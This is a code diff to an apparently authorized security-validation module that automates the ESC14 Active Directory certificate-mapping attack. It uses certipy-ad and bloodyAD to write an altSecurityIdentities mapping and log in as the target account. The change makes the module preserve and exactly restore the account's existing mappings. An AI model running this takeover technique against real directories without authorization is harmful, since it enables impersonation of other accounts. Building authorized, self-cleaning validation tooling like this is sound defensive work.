@@ -2,15 +2,16 @@
 
 The operator's current identity enrolls a certificate, then temporarily maps
 that certificate to an account whose altSecurityIdentities attribute is writable.
-Only a target-bound ticket login proves the identity handoff. This first slice
-requires the target attribute to be empty so a restore cannot overwrite another
-operator's mappings; weak pre-existing mapping variants are separate work.
+Only a target-bound ticket login proves the identity handoff. Existing target
+mappings are preserved and restored after the proof. Unexpected concurrent
+changes halt the restore so they cannot be silently overwritten.
 """
 
 from __future__ import annotations
 
 import re
 import tempfile
+from collections import Counter
 from pathlib import Path
 
 from cryptography import x509
@@ -120,12 +121,12 @@ class ADCSESC14Executor(ValidationExecutor):
     def steps_preview(self, ctx, finding, params):
         v = values(params)
         return [
-            f"read altSecurityIdentities on {v['target_account']}; require empty baseline",
+            f"read and preserve altSecurityIdentities on {v['target_account']}",
             f"certipy-ad req -ca {v['ca']} -template {v['template']} -target {v['ca_host']}",
             "parse private certificate; require client-auth EKU, SKI, no UPN SAN",
             "temporarily set strong X509:<SKI> mapping; read back",
             f"certipy-ad auth -username {v['target_account']} followed by cache-backed SMB on {v['reauth_target']}",
-            "restore empty mapping and destroy issued bearer files; read back absence",
+            "restore prior mappings and destroy issued bearer files; read back exact baseline",
         ]
 
     @staticmethod
@@ -172,7 +173,7 @@ class ADCSESC14Executor(ValidationExecutor):
         steps.append(StepRecord(label, ok, redact_argv(argv), res.returncode))
         return [v.strip() for v in _ALT.findall(output) if v.strip()] if ok else None
 
-    def _set(self, ctx, target, mapping, auth, steps, label):
+    def _set(self, ctx, target, mappings, auth, steps, label):
         user, _, bloody_auth = auth
         argv = [
             "bloodyAD",
@@ -190,7 +191,7 @@ class ADCSESC14Executor(ValidationExecutor):
             target,
             "altSecurityIdentities",
         ]
-        if mapping:
+        for mapping in mappings:
             argv += ["-v", mapping]
         res = ctx.runner.run(argv, timeout=ctx.config.tool_timeout_s)
         ok = res.returncode == 0 and not res.error and not res.timed_out
@@ -198,7 +199,9 @@ class ADCSESC14Executor(ValidationExecutor):
             StepRecord(
                 label,
                 ok,
-                redact_argv(argv[:-2] + ["<mapping>"]) if mapping else redact_argv(argv),
+                redact_argv(
+                    ["<mapping>" if i and argv[i - 1] == "-v" else arg for i, arg in enumerate(argv)]
+                ),
                 res.returncode,
             )
         )
@@ -207,19 +210,23 @@ class ADCSESC14Executor(ValidationExecutor):
     def teardown(self, ctx, obligation, steps=None):
         steps = [] if steps is None else steps
         target, mapping = obligation["target"], obligation.get("mapping")
+        baseline = obligation["baseline"]
         auth = self._auth(ctx)
         restored = False
         folder = Path(obligation["folder"])
         try:
             if auth is not None:
                 current = self._read(ctx, target, auth, steps, "read_esc14_before_restore")
-                if current == []:
+                if current is not None and Counter(current) == Counter(baseline):
                     restored = True
-                elif mapping and current == [mapping]:
-                    self._set(ctx, target, None, auth, steps, "remove_esc14_mapping")
-                    restored = (
-                        self._read(ctx, target, auth, steps, "verify_esc14_mapping_removed") == []
+                elif mapping and current is not None and Counter(current) == Counter(
+                    [*baseline, mapping]
+                ):
+                    wrote = self._set(
+                        ctx, target, baseline, auth, steps, "restore_esc14_baseline"
                     )
+                    after = self._read(ctx, target, auth, steps, "verify_esc14_baseline")
+                    restored = wrote and after is not None and Counter(after) == Counter(baseline)
         finally:
             _shred(folder)
         gone = all(not path.is_file() for path in folder.glob("*.pfx")) and all(
@@ -228,7 +235,7 @@ class ADCSESC14Executor(ValidationExecutor):
         return {
             "performed": True,
             "verified": restored and gone,
-            "method": "remove new mapping, read back absence, destroy issued PFX/cache",
+            "method": "restore exact prior mappings, read back, destroy issued PFX/cache",
         }
 
     def revealed_secrets(self, artifact):
@@ -266,9 +273,6 @@ class ADCSESC14Executor(ValidationExecutor):
         if baseline is None:
             errors.append("target_mapping_unreadable")
             return finish()
-        if baseline:
-            errors.append("target_mapping_occupied")
-            return finish()
         verdict = ctx.authorizer.authorize(
             "esc14_explicit_mapping", {"target_account": target, "ca_host": v["ca_host"]}
         )
@@ -301,7 +305,12 @@ class ADCSESC14Executor(ValidationExecutor):
                 "-out",
                 pfx.name,
             ]
-            obligation = {"target": target, "mapping": None, "folder": scratch}
+            obligation = {
+                "target": target,
+                "baseline": baseline,
+                "mapping": None,
+                "folder": scratch,
+            }
             ctx._pending_teardown = obligation
             mapped = authenticated = reauthed = False
             try:
@@ -323,12 +332,26 @@ class ADCSESC14Executor(ValidationExecutor):
                 )
                 if not mapping:
                     errors.append("strong_mapping_certificate_unavailable")
+                elif mapping in baseline:
+                    errors.append("esc14_mapping_already_present")
                 else:
                     obligation["mapping"] = mapping
                     mutation["applied"] = True  # certificate issuance remains in the CA DB
-                    wrote = self._set(ctx, target, mapping, auth, steps, "add_esc14_mapping")
-                    current = self._read(ctx, target, auth, steps, "verify_esc14_mapping_added")
-                    mapped = wrote and current == [mapping]
+                    before = self._read(ctx, target, auth, steps, "recheck_esc14_baseline")
+                    if before is None or Counter(before) != Counter(baseline):
+                        errors.append("esc14_baseline_changed")
+                    else:
+                        wrote = self._set(
+                            ctx, target, [*baseline, mapping], auth, steps, "add_esc14_mapping"
+                        )
+                        current = self._read(
+                            ctx, target, auth, steps, "verify_esc14_mapping_added"
+                        )
+                        mapped = (
+                            wrote
+                            and current is not None
+                            and Counter(current) == Counter([*baseline, mapping])
+                        )
                     if not mapped:
                         errors.append("esc14_mapping_unconfirmed")
                     else:
